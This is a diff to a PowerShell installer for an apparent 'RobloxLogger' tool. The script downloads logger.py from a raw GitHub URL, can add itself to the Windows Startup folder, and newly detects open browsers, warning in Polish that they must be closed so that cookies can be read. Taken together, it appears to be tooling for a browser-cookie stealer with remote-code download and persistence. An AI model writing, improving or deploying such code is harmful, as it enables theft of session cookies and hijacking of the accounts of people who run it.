@@ -6,7 +6,7 @@ $Branch = 'main'
 $Url    = "https://raw.githubusercontent.com/$Repo/$Branch/logger.py"
 $Dir    = Join-Path $env:LOCALAPPDATA 'RobloxLogger'
 $File   = Join-Path $Dir 'logger.py'
-$Autostart = $false          # $true = wpis w Startup
+$Autostart = $false          # $true = wpis w Startup (AUTOSTART w logger.py zostaw False)
 
 function Test-Py([string]$exe, [string[]]$pre) {
     try {
@@ -67,11 +67,22 @@ if ((Get-Item $File).Length -lt 2000 -or -not (Select-String -Path $File -Patter
     throw "Pobrany logger.py wyglada na uszkodzony ($Url)"
 }
 
+$otwarte = @()
+foreach ($p in 'chrome','msedge','brave','opera','vivaldi','firefox','librewolf') {
+    if (Get-Process -Name $p -ErrorAction SilentlyContinue) { $otwarte += $p }
+}
+if ($otwarte) {
+    Write-Host "[!] Otwarte przegladarki: $($otwarte -join ', ')" -ForegroundColor Yellow
+    Write-Host '    Zamknij je - inaczej czesc ciasteczek sie nie odczyta.' -ForegroundColor Yellow
+    Write-Host '    Start za 6 s, Ctrl+C aby przerwac...' -ForegroundColor Yellow
+    Start-Sleep -Seconds 6
+}
+
 if ($Autostart) {
     $startup = [Environment]::GetFolderPath('Startup')
     $cmd = Join-Path $startup 'RobloxLogger.cmd'
     $pre = if ($pyExe -eq 'py') { '-3 ' } else { '' }
-    Set-Content -Path $cmd -Encoding ASCII -Value "@echo off`r`nstart `"`" $pyw $pre`"$File`""
+    Set-Content -Path $cmd -Encoding Default -Value "@echo off`r`nstart `"`" $pyw $pre`"$File`""
     Write-Host "[+] Autostart: $cmd" -ForegroundColor DarkGray
 }
 
